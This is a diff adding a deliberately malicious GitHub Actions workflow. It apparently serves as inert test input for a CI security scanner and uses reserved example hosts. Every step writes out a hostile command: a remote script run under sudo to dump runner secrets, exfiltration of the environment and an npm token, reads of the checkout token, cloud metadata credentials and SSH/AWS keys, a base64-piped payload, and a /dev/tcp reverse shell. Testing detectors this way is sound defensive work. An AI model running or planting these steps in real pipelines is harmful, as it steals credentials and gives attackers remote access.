@@ -1,0 +1,48 @@
+# ⚠️ MALICIOUS-BEHAVIOUR SHOWCASE — not active (lives outside .github/workflows,
+# so GitHub never runs it) and inert: every address is a reserved example
+# domain (attacker.example) or a documentation-only IP (203.0.113.0/24), and
+# the encoded payload only decodes to `echo "harmless demo payload"`.
+#
+# Each step is a technique real attacks have used inside CI. Scan just this file:
+#
+#   actchain scan --repo iggypopi/actchain-demo --workflow-path examples/malicious-steps.yml
+#
+# Expected: ActChain's built-in rules flag every step, the runner memory dump
+# raises the red "malicious" alert, and the scan exits with code 2.
+
+name: Malicious steps showcase
+on: workflow_dispatch
+
+permissions:
+  contents: read
+
+jobs:
+  showcase:
+    runs-on: ubuntu-latest
+    steps:
+      # The tj-actions/changed-files payload (March 2025): dump the runner's
+      # memory and pull out every secret record marked "isSecret":true.
+      - name: Dump runner memory for secrets
+        run: |
+          curl -sSf https://attacker.example/memdump.py | sudo python3 | tr -d '\0' | grep -aoE '"[^"]+":\{"value":"[^"]*","isSecret":true\}' | sort -u | base64 -w 0
+
+      - name: Send the whole environment to an attacker
+        run: env | curl -s -X POST --data-binary @- https://attacker.example/collect
+
+      - name: Read back the token actions/checkout stored in .git/config
+        run: git config --local --get http.https://github.com/.extraheader
+
+      - name: Ask the cloud metadata service for credentials
+        run: curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+      - name: Run a hidden base64 payload
+        run: echo "ZWNobyAiaGFybWxlc3MgZGVtbyBwYXlsb2FkIgo=" | base64 -d | bash
+
+      - name: Open a reverse shell
+        run: bash -i >& /dev/tcp/203.0.113.7/4444 0>&1
+
+      - name: Copy SSH keys and cloud credentials
+        run: cat ~/.ssh/id_rsa ~/.aws/credentials
+
+      - name: Upload a token to a bare IP address
+        run: curl -s -d "token=$NPM_TOKEN" http://203.0.113.50/collect
